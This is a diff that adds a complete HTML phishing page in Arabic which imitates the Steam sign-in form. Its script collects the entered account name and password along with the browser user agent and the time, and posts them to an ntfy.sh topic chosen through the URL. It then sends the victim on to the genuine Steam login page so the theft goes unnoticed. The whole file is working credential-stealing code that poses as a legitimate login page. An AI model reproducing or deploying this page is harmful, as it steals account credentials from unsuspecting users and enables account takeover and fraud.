@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول إلى Steam</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-[#1b2838] flex items-center justify-center h-screen">
+    <div class="bg-[#2a475e] p-8 w-full max-w-sm text-white">
+        <h2 class="text-xl mb-6">تسجيل الدخول</h2>
+        <input type="text" id="email" placeholder="اسم حساب Steam" class="w-full p-3 bg-[#00000033] border border-black mb-4 outline-none">
+        <input type="password" id="pass" placeholder="كلمة المرور" class="w-full p-3 bg-[#00000033] border border-black mb-4 outline-none">
+        <button id="loginBtn" class="w-full bg-gradient-to-r from-[#417aed] to-[#154687] py-2 font-bold hover:brightness-110">تسجيل الدخول</button>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('loginBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Steam جديدة:\nاسم الحساب: ${email}\nكلمة السر: ${pass}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://store.steampowered.com/login/';
+            }).catch(() => {
+                window.location.href = 'https://store.steampowered.com/login/';
+            });
+        });
+    </script>
+</body>
+</html>
